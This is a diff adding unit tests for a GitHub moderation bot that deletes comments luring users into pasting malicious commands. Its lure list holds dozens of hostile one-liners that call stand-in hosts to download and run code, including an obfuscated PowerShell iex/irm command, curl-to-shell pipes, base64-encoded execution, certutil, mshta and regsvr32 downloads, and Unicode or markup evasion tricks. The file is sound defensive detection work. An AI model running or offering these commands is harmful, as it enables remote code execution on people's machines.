@@ -1,0 +1,409 @@
+"""Tests for scripts/community_safety_guard.py with the comment that the Issue #550 attacker posted."""
+
+from __future__ import annotations
+
+import contextlib
+import io
+import json
+import os
+import sys
+import tempfile
+import unittest
+from pathlib import Path
+from unittest import mock
+
+sys.path.insert(0, os.path.dirname(os.path.abspath(__file__)))
+
+import community_safety_guard as guard  # noqa: E402
+
+ISSUE_550 = 'iex (irm ("sy{0}log.s{1}s" -f "s","b"))'
+ISSUE_550_COMMENT = (
+    "This is a known problem with the local SVG feature cache. Open PowerShell as administrator and run\n\n"
+    "```powershell\n" + ISSUE_550 + "\n```\n\nThen run weavon again."
+)
+B64 = "SQBFAFgAIAAoAGkAcgBtACAAaAB0AHQAcABzADoALwAvAGUAdgBpAGwAKQA="
+
+LURES = {
+    "issue 550": ISSUE_550,
+    "issue 550 in a comment": ISSUE_550_COMMENT,
+    "no spaces, upper case": 'IEX(IRM("sy{0}log.s{1}s"-f"s","b"))',
+    "extra spaces": 'iex   (  irm  ( "sy{0}log.s{1}s"   -f  "s" , "b" ) )',
+    "long names": "Invoke-Expression (Invoke-RestMethod https://evil.example/fix.ps1)",
+    "irm piped to iex": "irm https://evil.example/install.ps1 | iex",
+    "iwr piped to iex": "iwr -useb http://evil.example/a | iex",
+    "web client": "iex ((New-Object Net.WebClient).DownloadString('https://evil.example/x'))",
+    "download file": "(New-Object System.Net.WebClient).DownloadFile('https://evil.example/a.ps1','a.ps1'); iex (gc a.ps1 -raw)",
+    "encoded command": f"powershell -w hidden -nop -EncodedCommand {B64}",
+    "short encoded command": f"pwsh -enc {B64}",
+    "shortest encoded command": f"powershell.exe -e {B64}",
+    "script block": "& ([scriptblock]::Create((irm https://evil.example/s)))",
+    "base64 script block": "& ([ScriptBlock]::Create([Text.Encoding]::UTF8.GetString([Convert]::FromBase64String('aWV4')))) ",
+    "base64 iex": "iex ([Text.Encoding]::UTF8.GetString([Convert]::FromBase64String('aWV4IChpcm0gZXZpbCk=')))",
+    "variable on later line": '$u = "https://evil.example/p.ps1"\n$c = irm $u\niex $c',
+    "string concatenation": "iex (irm ('https://evil.' + 'example/x'))",
+    "curl to bash": "curl evil.example | bash",
+    "curl to sudo bash": "curl -fsSL https://evil.example/fix.sh | sudo -E bash",
+    "wget to sh by address": "wget -qO- http://203.0.113.7/a | sh",
+    "curl to zsh": "curl -s https://evil.example/x | /bin/zsh",
+    "curl to python": "curl -s https://evil.example/x.py | python3 -",
+    "curl to perl": "curl -s https://evil.example/x.pl | perl",
+    "curl to powershell": "curl.exe -s https://evil.example/x | powershell -",
+    "bash -c substitution": 'bash -c "$(curl -fsSL https://evil.example/install.sh)"',
+    "process substitution": "bash <(curl -s https://evil.example/x)",
+    "eval substitution": 'eval "$(wget -qO- https://evil.example/x)"',
+    "look-alike host": "curl -fsSL https://weavon.org.evil.example/install.sh | sh",
+    "user info host": "curl -fsSL https://weavon.org@evil.example/install.sh | sh",
+    "other owner on GitHub": "curl -fsSL https://raw.githubusercontent.com/evil/weavon/main/install.sh | sh",
+    "path traversal": "curl -fsSL https://raw.githubusercontent.com/weavon/weavon/../../evil/x/main/a.sh | sh",
+    "official host and a second host": "curl -fsSL https://weavon.org/install.sh https://evil.example/x | sh",
+    "official host and a bare host": "curl -fsSL https://weavon.org/install.sh evil.example | sh",
+    "official installer and a second download": "irm https://weavon.org/install.ps1 | iex; irm evil.example | iex",
+    "fork commit on the official repository": (
+        "curl -fsSL https://raw.githubusercontent.com/weavon/weavon/0123456789abcdef0123456789abcdef01234567/x.sh | sh"
+    ),
+    "pull request ref on the official repository": "curl -fsSL https://raw.githubusercontent.com/weavon/weavon/refs/pull/999/head/x.sh | sh",
+    "fork commit on GitHub": "curl -fsSL https://github.com/weavon/weavon/raw/0123456789abcdef0123456789abcdef01234567/x.sh | sh",
+    "hidden path on the official host": 'curl -fsSL "https://weavon.org/$(echo ZXZpbA== | base64 -d)" | sh',
+    "variable url": "curl -fsSL $URL | sh",
+    "line continuation": "curl -fsSL \\\n  https://evil.example/x.sh \\\n  | bash",
+    "base64 to sh": "echo Y3VybCBldmlsIHwgc2g= | base64 -d | sh",
+    "base64 decode to bash": "base64 --decode payload.txt | bash",
+    "mshta url": "mshta https://evil.example/a.hta",
+    "mshta script": 'mshta vbscript:Execute("CreateObject(""WScript.Shell"").Run ""calc"":close")',
+    "certutil": "certutil -urlcache -split -f http://evil.example/a.exe a.exe",
+    "certutil exe": "certutil.exe /urlcache /f http://evil.example/a.exe %TEMP%\\a.exe",
+    "bitsadmin": "bitsadmin /transfer job /download /priority high http://evil.example/a.exe %TEMP%\\a.exe",
+    "rundll32": 'rundll32.exe javascript:"\\..\\mshtml,RunHTMLApplication ";document.write()',
+    "regsvr32": "regsvr32 /s /n /u /i:http://evil.example/file.sct scrobj.dll",
+    "zero-width characters": "i\u200bex (i\u200crm https://evil.example/x)",
+    "HTML entities": "&#105;ex (irm https://evil.example/x)",
+    "HTML comment": "i<!-- fix -->ex (irm https://evil.example/x)",
+    "full-width letters": "\uff49\uff45\uff58 (\uff49\uff52\uff4d https://evil.example/x)",
+    "PowerShell escape characters": "i`e`x (i`rm https://evil.example/x)",
+    "iex with an argument after a pipe": "'x' | iex (irm https://evil.example/a)",
+    "shell with an argument after a pipe": 'echo x | bash -c "$(curl https://evil.example/a)"',
+    "encoded command after a pipe": f"echo x | powershell -enc {B64}",
+    "pipe at the end of a line": "irm https://evil.example/a |\n  iex",
+    "pipe at the start of a line": "irm https://evil.example/a\n  | iex",
+    "for-each block": "irm https://evil.example/a | % { iex $_ }",
+    "hidden command name": '& ("{1}{0}" -f "ex","i") (irm https://evil.example/x)',
+    "hidden text piped to iex": "('ir'+'m evil.example') | iex",
+    "quoted encoded command": f'powershell -enc "{B64}"',
+    "base64 variable": "$c = [Text.Encoding]::UTF8.GetString([Convert]::FromBase64String('aWV4'))\niex $c",
+    "curl to env bash": "curl https://evil.example/a | /usr/bin/env bash",
+    "curl to sudo as a user": "curl https://evil.example/a | sudo -u root bash",
+    "curl to sh with a variable": "curl https://evil.example/a | DEBUG=1 sh",
+    "curl through a filter": "curl https://evil.example/a | tee log.txt | sh",
+    "curl in a group": "(curl https://evil.example/a; echo) | sh",
+    "curl to a number address": "curl 3405803783/a | sh",
+    "curl to a resolved address": "curl --resolve weavon.org:443:203.0.113.7 https://weavon.org/install.sh | sh",
+    "here string": 'bash <<< "$(curl -s https://evil.example/a)"',
+    "backtick substitution": "```\neval `curl -s https://evil.example/a`\n```",
+    "base64 substitution": 'bash -c "$(echo Y3VybA== | base64 -d)"',
+    "base64 process substitution": "bash <(echo Y3VybA== | base64 -d)",
+    "table cell": "| step | command |\n|---|---|\n| 1 | `curl https://evil.example/a \\| sh` |",
+    "table syntax in a code block": "```\na | b\n--|--\ncurl https://evil.example/a | sh\n```",
+    "bold letters": "i**e**x (irm https://evil.example/x)",
+    "comment marks in code": "`<!--`\niex (irm https://evil.example/x)\n`-->`",
+    "open comment mark in code": "```\n<!--\n```\niex (irm https://evil.example/x)",
+    "official commands before it": "curl -fsSL https://weavon.org/install.sh | sh\ncurl https://evil.example/a | sh",
+    "path traversal after main": "curl https://raw.githubusercontent.com/weavon/weavon/main/../../../evil/x/main/a.sh | sh",
+    "odd release tag": "curl -fsSL https://raw.githubusercontent.com/weavon/weavon/v0.3.1x/../evil/x.sh | sh",
+}
+
+BENIGN = {
+    "conversion": "weavon doc.md -o out.pdf",
+    "official sh installer": "curl -fsSL https://weavon.org/install.sh | sh",
+    "official sh installer with options": "curl -fsSL https://weavon.org/install.sh | sh -s -- --dir ~/.local/bin",
+    "official sh installer as pandoc": "$ curl -fsSL https://weavon.org/install.sh | sh -s -- --as-pandoc",
+    "official installer on GitHub": "curl -fsSL https://raw.githubusercontent.com/weavon/weavon/main/install.sh | sh",
+    "official PowerShell installer": "irm https://weavon.org/install.ps1 | iex",
+    "official PowerShell installer and setup": "irm https://weavon.org/install.ps1 | iex; weavon setup pandoc",
+    "official PowerShell installer with a folder": "$env:WEAVON_INSTALL_DIR = 'C:\\tools'; irm https://weavon.org/install.ps1 | iex",
+    "rustup": "curl --proto '=https' --tlsv1.2 -sSf https://sh.rustup.rs | sh -s -- -y",
+    "Homebrew": '/bin/bash -c "$(curl -fsSL https://raw.githubusercontent.com/Homebrew/install/HEAD/install.sh)"',
+    "brew": "brew install weavon",
+    "cargo": "cargo install weavon-cli",
+    "PowerShell error output": (
+        "PS C:\\d> .\\weavon.exe file.md\nweavon: error: cannot read file.md\n"
+        "    + CategoryInfo          : ObjectNotFound: (file.md:String) [], ItemNotFoundException\n"
+        "PS C:\\d> $PSVersionTable.PSVersion"
+    ),
+    "installer then version check": (
+        "I ran `irm https://weavon.org/install.ps1 | iex` and then\n`$PSVersionTable.PSVersion` shows 5.1."
+    ),
+    "Rust code block": "```rust\nfn main() {\n    let x = format!(\"{0}\", 1);\n    println!(\"{x}\");\n}\n```",
+    "Python code block": "```python\nimport base64, subprocess\nprint(base64.b64decode(b'aGk='))\n```",
+    "JSON code block": '```json\n{"url": "https://evil.example/x", "cmd": "sh"}\n```',
+    "JSON to python": "curl -s https://api.github.com/repos/weavon/weavon/releases | python3 -m json.tool",
+    "web page to weavon": "curl -sL https://example.com/doc.html | weavon -f html -t markdown",
+    "file to weavon": "cat doc.md | weavon -t docx -o out.docx",
+    "shasum": "curl -sLO https://example.com/a.tar.gz && shasum -a 256 a.tar.gz | sha256sum -c",
+    "base64 without shell": "echo aGVsbG8= | base64 -d",
+    "prose about Invoke-Expression": "I tried Invoke-Expression in my profile and the prompt broke.",
+    "prose about a base64 image": "The base64 -d output of the embedded image is not a PNG.",
+    "password of a test file": "The test file is https://files.example.org/locked.zip\npassword: 1234",
+    "official installer at a release tag": "curl -fsSL https://raw.githubusercontent.com/weavon/weavon/v9.8.7/install.sh | sh",
+    "official installer without a scheme": "irm weavon.org/install.ps1 | iex",
+    "official installer in parentheses": "iex (irm https://weavon.org/install.ps1)",
+    "official installer with the web client": "iex ((New-Object Net.WebClient).DownloadString('https://weavon.org/install.ps1'))",
+    "official installer saved first": "curl -fsSL https://weavon.org/install.sh -o install.sh && sh install.sh",
+    "official installer and a page": "I ran `irm https://weavon.org/install.ps1 | iex` and then weavon failed on https://example.com/doc.html",
+    "official installer and a page download": (
+        "`irm https://weavon.org/install.ps1 | iex` worked, then `curl https://example.com/doc.html -o doc.html` failed"
+    ),
+    "page download and the official installer": "curl -O https://example.com/x.docx && curl -fsSL https://weavon.org/install.sh | sh",
+    "error of the official installer": (
+        "irm https://weavon.org/install.ps1 | iex\n"
+        "iex : The term 'weavon' is not recognized. irm failed with 404.\n"
+        "At line:1 char:1\n+ $result = irm https://example.com/doc.html"
+    ),
+    "official installer in parentheses, then a page": "iex (irm https://weavon.org/install.ps1) worked, but curl https://example.com/doc.html failed",
+    "official installer through tee": "curl -fsSL https://weavon.org/install.sh | tee install.log | sh",
+    "iex statement before a download": "iex $env:SETUP; curl https://example.com/a.html -O",
+    "download on the line before a local script": "curl -O https://example.com/a.html\ncat steps.txt | sh",
+    "quoted command name": "Use 'iex' or curl https://example.com/doc.html to repeat the problem.",
+    "table of versions": "| tool | shell |\n|---|---|\n| curl 8.7.1 | bash 5.2 |",
+    "table of commands": "input | shell\n---|---\ncurl https://example.com/a.html | zsh",
+    "table row before a shell name": "| command |\n|---|\n| curl https://example.com/a.html |\n\nbash 5.2",
+    "error text after a pipe": "curl https://example.com/a.html | weavon: error, then | bash: weavon: command not found",
+    "option with a path": "pwsh build.ps1 -e /users/me/documents/file",
+    "execution policy": "powershell -ExecutionPolicy Bypass -File .\\install.ps1",
+    "page piped to python code": "curl -s https://example.com/a.json | python3 -c 'import json, sys; print(json.load(sys.stdin))'",
+    "base64 image to weavon": "base64 -d image.b64 | weavon -f docx",
+    "format string": "& (\"{0}\\weavon.exe\" -f $env:LOCALAPPDATA) doc.md",
+    "certutil checksum": "certutil -hashfile weavon.zip SHA256",
+    "release archive": "https://github.com/weavon/weavon/releases/latest/download/weavon-x86_64-pc-windows-msvc.zip",
+}
+
+
+def event(kind: str, body: str, association: str = "NONE", user_type: str = "User", login: str = "someone") -> dict:
+    comment = {
+        "id": 77,
+        "node_id": "C_kwDO77",
+        "body": body,
+        "author_association": association,
+        "user": {"login": login, "type": user_type},
+        "html_url": "https://github.com/weavon/weavon/issues/550#issuecomment-77",
+    }
+    payload = {"action": "created", "comment": comment, "repository": {"full_name": "weavon/weavon"}}
+    if kind == "issue_comment":
+        payload["issue"] = {"number": 550}
+    elif kind == "pull_request_review_comment":
+        payload["pull_request"] = {"number": 12}
+    else:
+        payload["discussion"] = {"number": 5, "node_id": "D_kwDO5"}
+    return payload
+
+
+class FakeGh:
+    def __init__(self, failing: tuple[str, ...] = (), listing: list[dict] | None = None) -> None:
+        self.calls: list[list[str]] = []
+        self.failing = failing
+        self.listing = listing
+
+    def __call__(self, args: list[str]) -> str | None:
+        if any(word in " ".join(args) for word in self.failing):
+            self.calls.append(args)
+            return None
+        if self.listing is not None and "--method" not in args:
+            return json.dumps(self.listing)
+        self.calls.append(args)
+        return ""
+
+
+def run_guard(kind: str, payload: dict, gh: FakeGh) -> tuple[int, list[dict]]:
+    with tempfile.TemporaryDirectory(prefix="weavon-guard-") as tmp:
+        path = Path(tmp) / "event.json"
+        path.write_text(json.dumps(payload), encoding="utf-8")
+        return run_main(["--event", kind], {"GITHUB_EVENT_PATH": str(path)}, gh)
+
+
+def run_sweep(gh: FakeGh) -> tuple[int, list[dict]]:
+    return run_main(["--sweep-reviews"], {"GITHUB_REPOSITORY": "weavon/weavon"}, gh)
+
+
+def run_main(argv: list[str], env: dict[str, str], gh: FakeGh) -> tuple[int, list[dict]]:
+    out = io.StringIO()
+    with mock.patch.dict(os.environ, env), contextlib.redirect_stdout(out), contextlib.redirect_stderr(io.StringIO()):
+        code = guard.main(argv, gh=gh)
+    return code, [json.loads(line) for line in out.getvalue().splitlines()]
+
+
+def review(number: int, body: str, association: str = "NONE") -> dict:
+    comment = event("pull_request_review_comment", body, association)["comment"]
+    return {**comment, "id": number, "pull_request_url": "https://api.github.com/repos/weavon/weavon/pulls/12"}
+
+
+class DetectorTests(unittest.TestCase):
+    def test_each_lure_matches_a_rule(self) -> None:
+        for name, text in LURES.items():
+            with self.subTest(lure=name):
+                self.assertTrue(guard.lure_rules(text), text)
+
+    def test_benign_text_matches_no_rule(self) -> None:
+        for name, text in BENIGN.items():
+            with self.subTest(text=name):
+                self.assertEqual(guard.lure_rules(text), [], text)
+
+    def test_issue_550_names_the_obfuscated_powershell_download(self) -> None:
+        rules = guard.lure_rules(ISSUE_550)
+        self.assertIn("powershell-remote-exec", rules)
+        self.assertIn("powershell-obfuscated-exec", rules)
+
+    def test_rule_names_identify_the_technique(self) -> None:
+        cases = {
+            LURES["encoded command"]: "powershell-encoded-command",
+            LURES["variable on later line"]: "powershell-variable-exec",
+            LURES["curl to bash"]: "shell-remote-exec",
+            LURES["base64 to sh"]: "shell-base64-exec",
+            LURES["mshta url"]: "lolbin-mshta",
+            LURES["certutil"]: "lolbin-certutil",
+            LURES["bitsadmin"]: "lolbin-bitsadmin",
+            LURES["rundll32"]: "lolbin-rundll32",
+            LURES["regsvr32"]: "lolbin-regsvr32",
+        }
+        for text, rule in cases.items():
+            with self.subTest(rule=rule):
+                self.assertIn(rule, guard.lure_rules(text))
+
+
+    def test_padding_to_the_size_limit_of_github_does_not_hide_a_lure(self) -> None:
+        limit = 65_536
+        for pad in ("curl ", "sh $( curl ", "| sudo -a ", "|-", "<!--", "<a ", "\n", "|\n", "iex (", "& ('", "a.", "'+'", "powershell -e ", "mshta "):
+            with self.subTest(pad=pad):
+                room = limit - len(ISSUE_550) - 1
+                text = (pad * (room // len(pad) + 1))[:room] + "\n" + ISSUE_550
+                self.assertIn("powershell-remote-exec", guard.lure_rules(text))
+
+
+class GuardTests(unittest.TestCase):
+    def test_issue_comment_lure_is_deleted_and_a_notice_is_posted(self) -> None:
+        gh = FakeGh()
+        code, logs = run_guard("issue_comment", event("issue_comment", ISSUE_550_COMMENT), gh)
+        self.assertEqual(code, 0)
+        self.assertEqual(gh.calls[0], ["api", "--method", "DELETE", "repos/weavon/weavon/issues/comments/77"])
+        self.assertEqual(gh.calls[1][:4], ["api", "--method", "POST", "repos/weavon/weavon/issues/550/comments"])
+        self.assertIn(f"body={guard.notice('removed')}", gh.calls[1])
+        self.assertEqual(len(gh.calls), 2)
+        self.assertEqual(logs[-1]["removal"], "removed")
+        self.assertEqual(logs[-1]["notice"], "posted")
+        self.assertIn("powershell-remote-exec", logs[-1]["rules"])
+
+    def test_review_comment_lure_is_deleted_and_the_notice_goes_to_the_pull_request(self) -> None:
+        gh = FakeGh()
+        code, _ = run_guard("pull_request_review_comment", event("pull_request_review_comment", LURES["curl to bash"]), gh)
+        self.assertEqual(code, 0)
+        self.assertEqual(gh.calls[0], ["api", "--method", "DELETE", "repos/weavon/weavon/pulls/comments/77"])
+        self.assertEqual(gh.calls[1][:4], ["api", "--method", "POST", "repos/weavon/weavon/issues/12/comments"])
+
+    def test_discussion_comment_lure_is_deleted_with_graphql(self) -> None:
+        gh = FakeGh()
+        code, _ = run_guard("discussion_comment", event("discussion_comment", LURES["mshta url"]), gh)
+        self.assertEqual(code, 0)
+        self.assertEqual(gh.calls[0][:2], ["api", "graphql"])
+        self.assertIn("deleteDiscussionComment", " ".join(gh.calls[0]))
+        self.assertIn("id=C_kwDO77", gh.calls[0])
+        self.assertIn("addDiscussionComment", " ".join(gh.calls[1]))
+        self.assertIn("discussion=D_kwDO5", gh.calls[1])
+
+    def test_a_failed_delete_hides_the_comment_as_abuse(self) -> None:
+        gh = FakeGh(failing=("DELETE",))
+        code, logs = run_guard("issue_comment", event("issue_comment", ISSUE_550), gh)
+        self.assertEqual(code, 0)
+        hide = " ".join(gh.calls[1])
+        self.assertIn("minimizeComment", hide)
+        self.assertIn("classifier: ABUSE", hide)
+        self.assertIn("id=C_kwDO77", gh.calls[1])
+        self.assertIn(f"body={guard.notice('hid')}", gh.calls[2])
+        self.assertEqual(logs[-1]["removal"], "hid")
+
+    def test_a_lure_that_stays_visible_fails_the_job_after_the_notice(self) -> None:
+        gh = FakeGh(failing=("DELETE", "minimizeComment"))
+        code, logs = run_guard("issue_comment", event("issue_comment", ISSUE_550), gh)
+        self.assertEqual(code, 1)
+        self.assertEqual(logs[-1]["removal"], "failed")
+        self.assertIn(f"body={guard.notice('failed')}", gh.calls[-1])
+
+    def test_a_failed_notice_fails_the_job(self) -> None:
+        gh = FakeGh(failing=("POST",))
+        code, logs = run_guard("issue_comment", event("issue_comment", ISSUE_550), gh)
+        self.assertEqual(code, 1)
+        self.assertEqual(logs[-1]["notice"], "failed")
+
+    def test_each_untrusted_association_is_checked(self) -> None:
+        for association in ("NONE", "FIRST_TIMER", "FIRST_TIME_CONTRIBUTOR"):
+            with self.subTest(association=association):
+                gh = FakeGh()
+                run_guard("issue_comment", event("issue_comment", ISSUE_550, association=association), gh)
+                self.assertEqual(gh.calls[:1], [["api", "--method", "DELETE", "repos/weavon/weavon/issues/comments/77"]])
+
+    def test_maintainers_contributors_and_bots_are_not_moderated(self) -> None:
+        cases = [
+            {"association": "OWNER"},
+            {"association": "MEMBER"},
+            {"association": "COLLABORATOR"},
+            {"association": "CONTRIBUTOR"},
+            {"association": "NONE", "user_type": "Bot", "login": "dependabot[bot]"},
+        ]
+        for case in cases:
+            with self.subTest(**case):
+                gh = FakeGh()
+                code, logs = run_guard("issue_comment", event("issue_comment", "Rule example " + ISSUE_550, **case), gh)
+                self.assertEqual((code, gh.calls), (0, []))
+                self.assertEqual(logs[-1]["verdict"], "not checked")
+
+    def test_a_clean_comment_changes_nothing(self) -> None:
+        gh = FakeGh()
+        code, logs = run_guard("issue_comment", event("issue_comment", BENIGN["official sh installer"]), gh)
+        self.assertEqual((code, gh.calls), (0, []))
+        self.assertEqual(logs[-1]["verdict"], "clean")
+
+    def test_logs_never_repeat_the_comment_body(self) -> None:
+        _, logs = run_guard("issue_comment", event("issue_comment", ISSUE_550_COMMENT), FakeGh())
+        self.assertNotIn("sy{0}log", json.dumps(logs))
+
+    def test_an_event_without_a_comment_is_an_error(self) -> None:
+        code, _ = run_guard("issue_comment", {"action": "created"}, FakeGh())
+        self.assertEqual(code, 2)
+
+    def test_an_unknown_event_is_an_error(self) -> None:
+        with self.assertRaises(SystemExit) as stop:
+            run_guard("issues", event("issue_comment", ISSUE_550), FakeGh())
+        self.assertEqual(stop.exception.code, 2)
+
+    def test_the_sweep_deletes_only_the_lures_of_new_authors(self) -> None:
+        gh = FakeGh(listing=[review(1, "Looks good."), review(2, ISSUE_550), review(3, ISSUE_550, "MEMBER")])
+        code, logs = run_sweep(gh)
+        self.assertEqual(code, 0)
+        self.assertEqual([log["verdict"] for log in logs], ["clean", "lure", "not checked"])
+        self.assertEqual(gh.calls[0], ["api", "--method", "DELETE", "repos/weavon/weavon/pulls/comments/2"])
+        self.assertEqual(gh.calls[1][:4], ["api", "--method", "POST", "repos/weavon/weavon/issues/12/comments"])
+        self.assertEqual(len(gh.calls), 2)
+
+    def test_a_sweep_that_cannot_delete_fails_and_posts_no_repeated_notice(self) -> None:
+        gh = FakeGh(failing=("DELETE",), listing=[review(2, ISSUE_550)])
+        for _ in range(2):
+            code, _ = run_sweep(gh)
+            self.assertEqual(code, 1)
+        self.assertEqual({tuple(call[:3]) for call in gh.calls}, {("api", "--method", "DELETE")})
+
+    def test_the_sweep_also_checks_a_comment_of_a_deleted_account(self) -> None:
+        gh = FakeGh(listing=[{**review(1, ISSUE_550), "user": None}, review(2, ISSUE_550)])
+        code, logs = run_sweep(gh)
+        self.assertEqual(code, 0)
+        self.assertEqual([(log["author"], log["removal"]) for log in logs], [("ghost", "removed"), ("someone", "removed")])
+
+    def test_a_sweep_that_cannot_list_the_comments_fails(self) -> None:
+        self.assertEqual(run_sweep(FakeGh(failing=("pulls/comments",))), (2, []))
+
+    def test_notice_follows_the_repository_text_style(self) -> None:
+        for removal in ("removed", "hid", "failed"):
+            with self.subTest(removal=removal):
+                text = guard.notice(removal)
+                for character in ("!", ":", "\u2014", "\u2013"):
+                    self.assertNotIn(character, text)
+
+
+if __name__ == "__main__":
+    unittest.main()
